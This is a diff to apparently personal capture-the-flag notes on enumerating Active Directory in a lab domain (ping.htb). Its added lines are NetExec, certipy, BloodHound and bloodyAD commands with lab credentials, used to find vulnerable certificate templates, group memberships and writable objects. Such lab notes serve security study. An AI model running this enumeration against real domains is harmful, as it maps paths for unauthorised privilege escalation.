@@ -27,5 +27,23 @@ nxc ldap dc1.ping.htb -u c.roberts -p AssumedBreach123 -k --gmsa
 // show there’s a certificate authority set up on this DC and the CA name
 nxc ldap dc1.ping.htb -u c.roberts -p AssumedBreach123 -k -M adcs
 
-
+// ECS 
 KRB5CCNAME=c.roberts.ccache certipy find -vulnerable -stdout -k -target dc1.ping.htb -dc-host dc1.ping.htb -ns 10.129.245.56
+
+// bloodhoud
+/*
+1. bloodhoud-ce-py seems collect less imformation than rusthoud
+2. bloodhoud-ce is just a Gui that I thank it is ugly
+3. nxc ldap --bloodhound use bloodhoud-ce too
+*/
+KRB5CCNAME=c.roberts.ccache bloodhound-ce-python -d ping.htb -k -u c.roberts -p AssumedBreach123 --auth-method kerberos  -ns 10.129.245.56 --zip --use-ldaps
+
+// another way to show dc list in forest 
+nxc ldap dc1.ping.htb -u C.Roberts -p AssumedBreach123 -k --dc-list
+
+// show current user group
+nxc ldap dc1.ping.htb -u C.Roberts -p AssumedBreach123 -k -M groupmembership -o USER=C.Roberts
+nxc ldap dc1.ping.htb -u C.Roberts -p AssumedBreach123 -k --groups "IT"
+
+// bloodyad
+KRB5CCNAME=c.roberts.ccache bloodyAD --host DC1.ping.htb -d ping.htb -k get writable
